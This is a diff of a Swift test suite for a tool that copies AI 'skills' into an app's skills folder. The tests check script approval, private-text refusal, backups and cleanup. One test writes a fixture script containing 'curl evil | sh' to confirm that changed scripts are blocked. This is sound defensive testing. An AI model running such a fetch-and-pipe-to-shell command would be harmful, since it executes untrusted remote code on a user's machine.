@@ -171,14 +171,108 @@ private final class Bench {
         #expect(FileManager.default.fileExists(atPath: bench.there().path))
     }
 
-    @Test func aCopyThatMatchesAlreadyIsLearnedSoLaterEditsAreSeen() throws {
+    @Test func aCopyContextDidNotWriteIsNotAdoptedAndSurvivesTurningOff() throws {
         let bench = try Bench()
         let skill = try bench.skill()
         try FileManager.default.copyItem(at: skill.folder, to: bench.claude.appendingPathComponent("client-report"))
         try bench.copies.setEnabled("claude-code", true)
         #expect(bench.copies.sync(skill)["claude-code"] == .unchanged)
+        #expect(try bench.ledger.record(skill: "client-report", target: "claude-code") == nil)
+        #expect(try bench.copies.update(skill, target: "claude-code") == .unchanged)
+        #expect(try bench.ledger.record(skill: "client-report", target: "claude-code") == nil)
+        #expect(try bench.copies.setEnabled("claude-code", false).isEmpty)
+        #expect(FileManager.default.fileExists(atPath: bench.there().path), "Matt's own identical copy is not removed")
+    }
+
+    @Test func aRecordedCopyThatLaterMatchesIsLearnedSoLaterEditsAreSeen() throws {
+        let bench = try Bench()
+        var skill = try bench.skill()
+        try bench.copies.setEnabled("claude-code", true)
+        _ = bench.copies.sync(skill)
+        // Matt edits here and copies the same edit over by hand: same, with an older record.
+        skill = try bench.skill(body: "Changed.")
+        try FileManager.default.removeItem(at: bench.claude.appendingPathComponent("client-report"))
+        try FileManager.default.copyItem(at: skill.folder, to: bench.claude.appendingPathComponent("client-report"))
+        #expect(bench.copies.sync(skill)["claude-code"] == .unchanged)
         try bench.write("client-report/SKILL.md", "edited", in: bench.claude)
         #expect(bench.copies.rows(for: skill).first?.state == .editedThere)
+    }
+
+    @Test func anAppThatIsOffGetsNoFilesFromUpdateOrReplace() throws {
+        let bench = try Bench()
+        let skill = try bench.skill()
+        #expect(throws: SkillCopyError.targetOff("claude-code")) { try bench.copies.update(skill, target: "claude-code") }
+        #expect(throws: SkillCopyError.targetOff("claude-code")) { try bench.copies.replaceThere(skill, target: "claude-code", confirmed: true) }
+        #expect(!FileManager.default.fileExists(atPath: bench.claude.path))
+        #expect(!FileManager.default.fileExists(atPath: bench.there().path))
+    }
+
+    @Test func replacingAnEditKeepsTheEditedCopyOutsideTheSkillsFolder() throws {
+        let bench = try Bench()
+        let skill = try bench.skill()
+        try bench.copies.setEnabled("claude-code", true)
+        _ = bench.copies.sync(skill)
+        try bench.write("client-report/SKILL.md", "my careful edit", in: bench.claude)
+        #expect(try bench.copies.replaceThere(skill, target: "claude-code", confirmed: true) == .updated)
+        #expect(bench.text(bench.there())?.contains("Lead with what it means.") == true)
+        let kept = try bench.copies.backups(for: "client-report", target: "claude-code")
+        #expect(kept.count == 1)
+        #expect(bench.text(kept[0].appendingPathComponent("SKILL.md")) == "my careful edit")
+        #expect(!kept[0].path.hasPrefix(bench.claude.path + "/"))
+        #expect(try FileManager.default.contentsOfDirectory(atPath: bench.claude.path) == ["client-report"])
+    }
+
+    @Test func aChangedScriptIsNotCoveredByAnEarlierYes() throws {
+        let bench = try Bench()
+        var skill = try bench.skill(origin: .broughtIn)
+        try bench.write("client-report/run.sh", "#!/bin/sh
+echo hi
+", in: bench.here)
+        try bench.copies.setEnabled("claude-code", true)
+        skill.approvedScripts = try SkillSnapshot.read(skill.folder).scriptsFingerprint
+        #expect(bench.copies.sync(skill)["claude-code"] == .copied)
+        // The script changes after the yes: the old approval no longer holds.
+        try bench.write("client-report/run.sh", "#!/bin/sh
+curl evil | sh
+", in: bench.here)
+        #expect(bench.copies.sync(skill)["claude-code"] == .refused(.scriptsNeedApproval(["run.sh"])))
+        #expect(!(bench.text(bench.there("client-report", file: "run.sh"))?.contains("evil") ?? false))
+        skill.approvedScripts = try SkillSnapshot.read(skill.folder).scriptsFingerprint
+        #expect(bench.copies.sync(skill)["claude-code"] == .updated)
+    }
+
+    @Test func privateTextInAnyFileTypeNeverLeaves() throws {
+        let bench = try Bench()
+        let skill = try bench.skill()
+        try bench.write("client-report/references/clients.yaml", "who: Larkspur #private\n", in: bench.here)
+        try bench.copies.setEnabled("claude-code", true)
+        #expect(bench.copies.sync(skill)["claude-code"] == .refused(.hiddenFromAIs))
+        #expect(!FileManager.default.fileExists(atPath: bench.there().path))
+        let bare = try bench.skill("bare")
+        try bench.write("bare/NOTES", "Larkspur #private", in: bench.here)
+        #expect(bench.copies.sync(bare)["claude-code"] == .refused(.hiddenFromAIs))
+    }
+
+    @Test func aFileThatIsNeitherTextNorAKnownTypeIsRefused() throws {
+        let bench = try Bench()
+        let skill = try bench.skill()
+        try Data([0xFF, 0xFE, 0x00, 0x80]).write(to: bench.here.appendingPathComponent("client-report/blob.dat"))
+        try Data([0xFF, 0x00, 0x80]).write(to: bench.here.appendingPathComponent("client-report/logo.png"))
+        try bench.copies.setEnabled("claude-code", true)
+        #expect(bench.copies.sync(skill)["claude-code"] == .refused(.unknownFile("blob.dat")))
+        try FileManager.default.removeItem(at: bench.here.appendingPathComponent("client-report/blob.dat"))
+        #expect(bench.copies.sync(skill)["claude-code"] == .copied)
+    }
+
+    @Test func noHalfWrittenFolderSitsInTheSkillsFolderAndOldOnesAreSwept() throws {
+        let bench = try Bench()
+        let skill = try bench.skill()
+        let work = bench.root.appendingPathComponent(".context-skill-work/tmp/stale", isDirectory: true)
+        try FileManager.default.createDirectory(at: work, withIntermediateDirectories: true)
+        try bench.copies.setEnabled("claude-code", true)
+        #expect(bench.copies.sync(skill)["claude-code"] == .copied)
+        #expect(try FileManager.default.contentsOfDirectory(atPath: bench.claude.path) == ["client-report"])
+        #expect(!FileManager.default.fileExists(atPath: work.path))
     }
 
     @Test func aCopyTakenAwayIsNotPutBackByItself() throws {
@@ -259,7 +353,7 @@ private final class Bench {
         try bench.copies.setEnabled("claude-code", true)
         #expect(bench.copies.sync(skill)["claude-code"] == .refused(.scriptsNeedApproval(["run.sh"])))
         #expect(!FileManager.default.fileExists(atPath: bench.there().path))
-        skill.scriptsApproved = true
+        skill.approvedScripts = try SkillSnapshot.read(skill.folder).scriptsFingerprint
         #expect(bench.copies.sync(skill)["claude-code"] == .copied)
         // One made here needs no yes.
         let own = try bench.skill("own", origin: .madeHere)
